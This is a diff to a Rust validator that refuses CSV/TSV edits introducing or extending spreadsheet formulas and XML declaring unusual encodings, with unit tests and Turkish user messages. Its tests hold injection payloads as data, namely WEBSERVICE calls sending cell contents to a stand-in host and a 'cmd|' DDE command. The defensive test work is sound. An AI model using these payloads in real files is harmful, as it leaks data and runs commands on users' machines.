@@ -32,10 +32,14 @@ const NOT_PLAIN_TEXT: &str = "Güvenlik için yalnızca düz metin dosyaları ya
 const FORMULA: &str = "Bu CSV/TSV dosyasında tablo programının formül sayıp çalıştıracağı bir \
                        hücre var (=, @ ya da sayı olmayan + veya - ile başlıyor). Formül \
                        gerekiyorsa çizelge araçlarıyla .xlsx dosyası oluştur; yazıysa hücreye \
-                       harfle ya da sayıyla başla.";
+                       harfle ya da sayıyla başla. Zaten formül olan bir satırda formülden \
+                       satır sonuna kadar hiçbir şeyi değiştirme; yalnızca öndeki hücreleri ya \
+                       da başka satırları düzenle.";
 const ACTIVE: &str = "Bu XML, açıldığında tablo programını ya da tarayıcıyı harekete geçirecek \
                       bölümler içerdiği için yazılmadı. Yalnızca veri içeren XML ya da düz metin \
                       yazabilirim.";
+const ENCODING: &str = "Bu XML, UTF-8 ya da windows-1254 dışında bir kodlama bildirdiği için \
+                        yazılmadı. Baştaki encoding değerini UTF-8 yap ya da kaldır.";
 
 /// The lower-case extension of the file `path` names, if it may be written.
 pub(super) fn extension(path: &str) -> Result<&'static str, ToolError> {
@@ -65,6 +69,9 @@ pub(super) fn extension(path: &str) -> Result<&'static str, ToolError> {
 pub(super) fn check(extension: &str, old: Option<&str>, new: &str) -> Result<(), ToolError> {
     let (found, why): (fn(&str) -> Vec<String>, _) = match extension {
         "csv" | "tsv" => (formulas, FORMULA),
+        // The checks below read this program's text. A program told another
+        // encoding would read something else, so this holds for old files too.
+        "xml" if foreign_encoding(new) => return Err(ToolError::Refused(ENCODING)),
         "xml" => (active_parts, ACTIVE),
         _ => return Ok(()),
     };
@@ -79,6 +86,31 @@ pub(super) fn check(extension: &str, old: Option<&str>, new: &str) -> Result<(),
         }
     }
     Ok(())
+}
+
+/// Whether an XML declaration names an encoding the file tools do not write.
+fn foreign_encoding(text: &str) -> bool {
+    let lower = text.to_ascii_lowercase();
+    lower.match_indices("<?xml").any(|(at, found)| {
+        let rest = &lower[at + found.len()..];
+        // `<?xml-stylesheet` is something else.
+        if !rest.starts_with(char::is_whitespace) {
+            return false;
+        }
+        let declaration = rest.split("?>").next().unwrap_or_default();
+        let Some((_, after)) = declaration.split_once("encoding") else {
+            return false;
+        };
+        let value = after
+            .trim_start()
+            .strip_prefix('=')
+            .map(str::trim_start)
+            .and_then(|value| {
+                let quote = value.chars().next().filter(|c| matches!(c, '"' | '\''))?;
+                value[1..].split_once(quote)
+            });
+        !matches!(value, Some(("utf-8" | "windows-1254", _)))
+    })
 }
 
 fn active_parts(text: &str) -> Vec<String> {
@@ -115,6 +147,8 @@ fn formulas(text: &str) -> Vec<String> {
         found.push("sep=".to_owned());
     }
     let mut start = 0;
+    // Where the line of the latest formula ends.
+    let mut covered = 0;
     for piece in text.split(['\n', '\r', ';', ',', '\t']) {
         let cell = piece.trim_start_matches(padding);
         let formula = match cell.chars().next() {
@@ -122,9 +156,13 @@ fn formulas(text: &str) -> Vec<String> {
             Some('+' | '-' | '＋' | '－') => !is_plain_number(cell),
             _ => false,
         };
-        if formula {
-            let at = start + piece.len() - cell.len();
-            found.push(whole_formula(text, start, at).to_owned());
+        let at = start + piece.len() - cell.len();
+        // With `;` as the separator, `-5,5+X()` is one cell and a formula.
+        let formula = formula || continues_as_formula(&text[at..], cell);
+        if formula && at >= covered {
+            let rest = rest_of_line(text, at);
+            covered = at + rest.len();
+            found.push(rest.to_owned());
         }
         // Every separator is one byte.
         start += piece.len() + 1;
@@ -150,30 +188,42 @@ fn is_plain_number(cell: &str) -> bool {
             .all(|c| c.is_ascii_digit() || c.is_whitespace() || ".()-%₺€$".contains(c))
 }
 
-/// The formula starting at `at`, in a cell that starts at `cell`: up to where
-/// the cell ends, so that a change further inside it counts as a new one.
-fn whole_formula(text: &str, cell: usize, at: usize) -> &str {
-    let quoted = text[cell..at].contains('"');
-    let (mut depth, mut quote) = (0_u32, None);
-    let mut chars = text[at..].char_indices().peekable();
-    while let Some((offset, c)) = chars.next() {
-        let ends = if quoted {
-            // In a quoted cell `""` is a quote; a single one closes it.
-            c == '"' && chars.next_if(|&(_, next)| next == '"').is_none()
-        } else {
-            match (quote, c) {
-                (Some(open), c) if c == open => quote = None,
-                (Some(_), _) => {}
-                (None, '"' | '\'') => quote = Some(c),
-                (None, '(') => depth += 1,
-                (None, ')') => depth = depth.saturating_sub(1),
-                _ => {}
-            }
-            matches!(c, '\n' | '\r')
-                || (quote.is_none() && depth == 0 && matches!(c, ';' | ',' | '\t'))
-        };
-        if ends {
-            return &text[at..at + offset];
+/// Whether a signed number, cut off at a comma, goes on as a formula that can
+/// call something: the comma is then the decimal one.
+fn continues_as_formula(from: &str, cell: &str) -> bool {
+    if !matches!(cell.chars().next(), Some('+' | '-' | '＋' | '－')) {
+        return false;
+    }
+    let Some(rest) = from[cell.len()..].strip_prefix(',') else {
+        return false;
+    };
+    let rest = rest
+        .split([';', '\t', '\n', '\r'])
+        .next()
+        .unwrap_or_default();
+    rest.trim_start()
+        .starts_with(|c: char| c.is_ascii_digit() || "+-*/^&<>=%)".contains(c))
+        && rest.contains(['(', '!', '|'])
+}
+
+/// Everything from the formula at `at` to the end of its line, so that any
+/// change to it or after it counts as a new formula. Separators and closing
+/// quotes do not end it: what follows them may still belong to the cell. A line
+/// break inside quotes is part of the line.
+fn rest_of_line(text: &str, at: usize) -> &str {
+    // Whether the cell the formula is in was opened with a quote. A quote right
+    // after other text closed the cell before it.
+    let before = text[..at].trim_end_matches(padding);
+    let mut lead = &text[before.len()..at];
+    if !before.is_empty() && !before.ends_with([';', ',']) {
+        lead = lead.strip_prefix('"').unwrap_or(lead);
+    }
+    let mut quoted = lead.contains('"');
+    for (offset, c) in text[at..].char_indices() {
+        match c {
+            '"' => quoted = !quoted,
+            '\n' | '\r' if !quoted => return &text[at..at + offset],
+            _ => {}
         }
     }
     &text[at..]
@@ -274,8 +324,8 @@ mod tests {
     fn an_edit_is_not_blamed_for_what_was_there() {
         let old = "a;=TOPLA(1,2);b\n\"=X(\"\"u\"\")\";c";
         for new in [
-            "z;=TOPLA(1,2);y\n\"=X(\"\"u\"\")\";c",
-            "\"=X(\"\"u\"\")\";d\na;=TOPLA(1,2)",
+            "z;=TOPLA(1,2);b\n\"=X(\"\"u\"\")\";c",
+            "\"=X(\"\"u\"\")\";c\na;=TOPLA(1,2);b\nyeni;satır",
         ] {
             assert_eq!(check("csv", Some(old), new), Ok(()), "{new}");
         }
@@ -286,6 +336,76 @@ mod tests {
             "a;=TOPLA(1,2);=TOPLA(1,2)",
         ] {
             assert!(check("csv", Some(old), new).is_err(), "{new}");
+        }
+    }
+
+    #[test]
+    fn a_formula_cannot_be_grown_by_an_edit() {
+        let refused = Err(ToolError::Refused(FORMULA));
+        for (old, new) in [
+            (
+                "Ali;\"=B2\"",
+                "Ali;\"=B2\"&WEBSERVICE(\"http://x.example/?d=\"&A2)",
+            ),
+            ("=B2*1", "=B2*1,5+WEBSERVICE(\"http://x.example\")"),
+            ("=B2;x", "=B2;x\"&WEBSERVICE(A2)"),
+            ("a;\"=B2\nx\"", "a;\"=B2\nx\"&WEBSERVICE(A2)"),
+            ("a;\"=B2\nx\"", "a;\"=B2\ny\""),
+            ("\"\n=B2\nx\"", "\"\n=B2\nx+WEBSERVICE(A2)\""),
+            ("a;=B2\nx", "a;\"=B2\nx\""),
+            ("a;-5", "a;-5,5+WEBSERVICE(A2)"),
+            ("a;-5", "a;-5,+cmd|'/c calc'!A0"),
+        ] {
+            assert_eq!(check("csv", Some(old), new), refused, "{new:?}");
+        }
+        // Other lines, and cells before the formula, stay editable.
+        for (old, new) in [
+            ("Ali;\"=B2\"\nx", "Veli;\"=B2\"\ny"),
+            ("a;=B2*1\r\nson", "a;b;=B2*1\r\nbaşka;5"),
+            ("\"a\"\n=B2\nx", "\"a\"\n=B2\ny"),
+            ("a;\"=B2\nx\";c\nd", "z;\"=B2\nx\";c\ne"),
+        ] {
+            assert_eq!(check("csv", Some(old), new), Ok(()), "{new:?}");
+        }
+        // Negative numbers beside text in a comma separated file are not formulas.
+        for text in ["1,-5,Ali (müdür)", "-5,3\n-2,Ayşe", "-1,2,(3)\n5"] {
+            let expected = if text.starts_with("-1") {
+                refused
+            } else {
+                Ok(())
+            };
+            assert_eq!(check("csv", None, text), expected, "{text:?}");
+        }
+    }
+
+    #[test]
+    fn a_line_full_of_formulas_is_kept_once() {
+        let line = "=1;".repeat(100_000);
+        assert_eq!(formulas(&line), [line]);
+    }
+
+    #[test]
+    fn xml_in_another_encoding_is_refused() {
+        for text in [
+            "<?xml version=\"1.0\" encoding=\"UTF-7\"?><a/>",
+            "<?xml version='1.0' encoding = 'utf-16'?><a/>",
+            "<?XML version=\"1.0\" ENCODING\n=\n\"iso-8859-9\"?><a/>",
+            "\u{feff}<?xml version=\"1.0\" encoding=ibm037?><a/>",
+        ] {
+            for old in [None, Some(text)] {
+                assert_eq!(
+                    check("xml", old, text),
+                    Err(ToolError::Refused(ENCODING)),
+                    "{text}"
+                );
+            }
+        }
+        for text in [
+            "<?xml version=\"1.0\" encoding=\"UTF-8\"?><a/>",
+            "<?xml version='1.0' encoding = 'Windows-1254' ?><a/>",
+            "<a encoding=\"x\">encoding=utf-7</a>",
+        ] {
+            assert_eq!(check("xml", None, text), Ok(()), "{text}");
         }
     }
 
